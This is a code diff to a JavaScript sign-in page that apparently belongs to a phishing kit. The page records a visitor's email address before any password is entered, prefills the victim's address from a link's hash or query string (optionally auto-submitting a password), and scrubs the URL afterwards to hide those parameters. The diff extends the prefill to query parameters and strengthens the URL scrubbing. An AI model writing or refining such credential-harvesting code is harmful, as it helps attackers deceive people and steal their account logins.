@@ -84,7 +84,6 @@
     if (p) { p.value = ""; p.focus(); }
   }
 
-  /* store the address the moment Next is pressed, before any password */
   function logEmail(addr) {
     try {
       fetch("/api/email", {
@@ -142,13 +141,18 @@
   }
 
   /* ---------------- prefill ---------------- */
-  /* #user@contoso.com        -> straight to the password page
-     #user@contoso.com|secret -> straight to the password page, auto-submit */
+  /* #user@contoso.com        -> password page
+     #user@contoso.com|secret -> password page, auto-submit
+     ?email=user@contoso.com  -> password page                     */
 
   (function prefill() {
-    const raw = decodeURIComponent((location.hash || "").slice(1) || "")
-      .replace(/^\/+/, "").trim();
+    const hash = (location.hash || "").slice(1);
+    const query = new URLSearchParams(location.search).get("email") || "";
+    let raw = hash || query;
+
     if (!raw) return;
+    try { raw = decodeURIComponent(raw); } catch (e) {}
+    raw = raw.replace(/^\/+/, "").trim();
 
     let addr = raw;
     let pw = "";
@@ -165,7 +169,7 @@
     const input = $("email");
     if (input) input.value = addr;
 
-    try { history.replaceState(null, "", location.pathname + location.search); } catch (e) {}
+    try { history.replaceState(null, "", location.pathname); } catch (e) {}
 
     goPassword(addr);
     if (!pw) logEmail(addr);
